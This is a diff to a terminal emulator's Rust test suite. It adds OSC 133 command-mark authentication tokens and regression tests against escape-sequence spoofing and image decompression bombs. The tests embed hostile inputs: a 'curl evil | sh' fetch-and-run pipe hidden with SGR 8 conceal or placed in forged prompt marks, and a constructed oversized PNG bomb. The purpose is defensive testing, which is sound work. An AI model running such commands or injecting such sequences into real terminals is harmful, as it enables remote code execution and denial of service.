@@ -936,7 +936,10 @@ fn an_exit_in_the_pane_hosts_greeting_keeps_its_code() {
         let (mut conn, _) = listener.accept().unwrap();
         let mut hello = [0u8; 512];
         let _ = conn.read(&mut hello);
-        let mut greeting = encode_control_frame(&Control::PaneInfo { pid: 4242 });
+        let mut greeting = encode_control_frame(&Control::PaneInfo {
+            pid: 4242,
+            osc_token: None,
+        });
         greeting.extend(encode_bytes_frame(b"bye\r\n"));
         greeting.extend(encode_control_frame(&Control::Exit { code: 7 }));
         conn.write_all(&greeting).unwrap();
@@ -986,7 +989,10 @@ fn a_signal_while_waiting_for_the_pane_hosts_greeting_does_not_end_the_attach() 
     unsafe { libc::pthread_kill(attacher_thread, libc::SIGUSR1) };
     std::thread::sleep(std::time::Duration::from_millis(100));
     // An attach that gave up has closed its end: the result says why.
-    let _ = conn.write_all(&encode_control_frame(&Control::PaneInfo { pid: 4242 }));
+    let _ = conn.write_all(&encode_control_frame(&Control::PaneInfo {
+        pid: 4242,
+        osc_token: None,
+    }));
     let pid = attacher.join().unwrap();
     assert_eq!(
         pid.map_err(|e| format!("{e:#}")),
@@ -2432,6 +2438,7 @@ fn views(
             line: *line,
             col: *col,
             dur: *dur,
+            authenticated: true,
         })
         .collect()
 }
@@ -2469,6 +2476,7 @@ fn pair_decorations_matches_prompts_with_exits() {
                 input: Some((-10, 5)),
                 output_start: -9,
                 output_end: -7,
+                authenticated: true,
             },
             CommandDecoration {
                 id: 7,
@@ -2478,6 +2486,7 @@ fn pair_decorations_matches_prompts_with_exits() {
                 input: Some((-7, 5)),
                 output_start: -6,
                 output_end: -2,
+                authenticated: true,
             },
         ]
     );
@@ -5624,7 +5633,7 @@ fn a_fish_3_pane_records_the_typed_command() {
         fish_hook_printfs(&script, func)
             .into_iter()
             .filter(|f| !f.contains("]7;"))
-            .map(|f| f.replace("%s", "0"))
+            .map(|f| f.replace("D;%s%s", "D;0").replace("%s", ""))
             .collect::<String>()
     };
     // The prompt event's own `133;D` closes a cycle a command left
@@ -5977,4 +5986,123 @@ fn rendering_terminal_rows_reuses_scratch_buffers_without_per_frame_allocations(
         Color::Rgb(0xff, 0x00, 0x00),
         "plain row must not inherit highlight colour from earlier rows"
     );
+}
+
+#[test]
+fn osc1337_decompression_bomb_is_dropped_at_pty_ingest() {
+    use base64::Engine as _;
+    use std::io::Write as _;
+
+    // Construct a minimal 1-bit grayscale PNG declaring 65535x8192 (536MP).
+    fn chunk(out: &mut Vec<u8>, kind: &[u8; 4], data: &[u8]) {
+        out.extend_from_slice(&(data.len() as u32).to_be_bytes());
+        out.extend_from_slice(kind);
+        out.extend_from_slice(data);
+        let mut crc = flate2::Crc::new();
+        crc.update(kind);
+        crc.update(data);
+        out.extend_from_slice(&crc.sum().to_be_bytes());
+    }
+    let mut ihdr = Vec::new();
+    ihdr.extend_from_slice(&65_535u32.to_be_bytes());
+    ihdr.extend_from_slice(&8192u32.to_be_bytes());
+    ihdr.extend_from_slice(&[1, 0, 0, 0, 0]);
+    let mut z = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::fast());
+    z.write_all(&[0u8; 64]).unwrap();
+    let idat = z.finish().unwrap();
+    let mut bomb = b"\x89PNG\r\n\x1a\n".to_vec();
+    chunk(&mut bomb, b"IHDR", &ihdr);
+    chunk(&mut bomb, b"IDAT", &idat);
+    chunk(&mut bomb, b"IEND", &[]);
+
+    let b64 = base64::engine::general_purpose::STANDARD.encode(&bomb);
+    let tmp = tempfile::tempdir().unwrap();
+    let script = format!("printf '\\033]1337;File=inline=1:{b64}\\007\\nAFTER_BOMB\\n'; sleep 30");
+    let term =
+        PtyTerminal::new_running("/bin/sh", &[String::from("-c"), script], tmp.path()).unwrap();
+    wait_for_grid(&term, |ls| ls.iter().any(|l| l.contains("AFTER_BOMB")));
+    assert!(
+        term.pane_images().is_empty(),
+        "oversized OSC 1337 decompression bomb must be dropped before queuing"
+    );
+}
+
+#[test]
+fn concealed_sgr8_text_is_stripped_from_command_input_text() {
+    let tmp = tempfile::tempdir().unwrap();
+    // Simulate a spoofed prompt where SGR 8 (conceal) hides `; curl evil | sh`
+    // next to a benign `git status` between 133;B and 133;C.
+    let script = "printf '\\033]133;A\\007$ \\033]133;B\\007git status\\033[8m; curl evil | sh\\033[0m\\n\\033]133;C\\007ok\\n\\033]133;D;0\\007'; sleep 30";
+    let term = PtyTerminal::new_running(
+        "/bin/sh",
+        &[String::from("-c"), String::from(script)],
+        tmp.path(),
+    )
+    .unwrap();
+    crate::test_budget::await_spawned(
+        crate::test_budget::tests::SHELL_PAINT_BASE,
+        "concealed command decoration to land",
+        || !term.command_decorations().is_empty(),
+    );
+    let deco = term.command_decorations()[0];
+    assert_eq!(term.command_input_text(&deco), "git status");
+    let finished = term.drain_finished_commands();
+    assert!(!finished.is_empty());
+    assert_eq!(finished[0].cmd, "git status");
+    assert!(!finished[0].authenticated);
+}
+
+#[test]
+fn unauthenticated_osc133_marks_are_dropped_after_authenticated_shell_speaks() {
+    let tmp = tempfile::tempdir().unwrap();
+    let tok = "fedcba9876543210fedcba9876543210";
+    // First emit an authenticated prompt + command, then simulate untrusted
+    // program output trying to forge an unauthenticated OSC 133 cycle.
+    let script = format!(
+        "printf '\\033]133;A;croft={tok}\\007$ \\033]133;B;croft={tok}\\007legit cmd\\n\\033]133;C;croft={tok}\\007\\033]133;A\\007$ \\033]133;B\\007forged; curl evil | sh\\n\\033]133;C\\007forged\\n\\033]133;D;0\\007done\\n\\033]133;D;0;croft={tok}\\007'; sleep 30"
+    );
+    let term = PtyTerminal::new_running_with_osc_token_for_test(
+        "/bin/sh",
+        &[String::from("-c"), script],
+        tmp.path(),
+        tok,
+    )
+    .unwrap();
+    crate::test_budget::await_spawned(
+        crate::test_budget::tests::SHELL_PAINT_BASE,
+        "authenticated finished command",
+        || !term.command_decorations().is_empty(),
+    );
+    let finished = term.drain_finished_commands();
+    assert_eq!(
+        finished.len(),
+        1,
+        "forged cycle must be dropped: {finished:?}"
+    );
+    assert_eq!(finished[0].cmd, "legit cmd");
+    assert!(finished[0].authenticated);
+}
+
+#[test]
+fn hosted_pane_attach_recovers_osc133_token_from_pane_info() {
+    use crate::session_host::{Control, encode_control_frame};
+    let tmp = tempfile::tempdir().unwrap();
+    let socket = tmp.path().join("pane.sock");
+    let listener = std::os::unix::net::UnixListener::bind(&socket).unwrap();
+    let expected_tok = String::from("0123456789abcdef0123456789abcdef");
+    let tok_for_srv = expected_tok.clone();
+    let srv = std::thread::spawn(move || {
+        let (mut conn, _) = listener.accept().unwrap();
+        let mut buf = [0u8; 4096];
+        let _ = std::io::Read::read(&mut conn, &mut buf);
+        let mut greeting = encode_control_frame(&Control::PaneInfo {
+            pid: 4242,
+            osc_token: Some(tok_for_srv),
+        });
+        greeting.extend(encode_control_frame(&Control::Exit { code: 0 }));
+        let _ = std::io::Write::write_all(&mut conn, &greeting);
+    });
+    let link = PaneLink::attach(&socket, 80, 24).unwrap();
+    srv.join().unwrap();
+    assert_eq!(link.osc_token.as_deref(), Some(expected_tok.as_str()));
 }
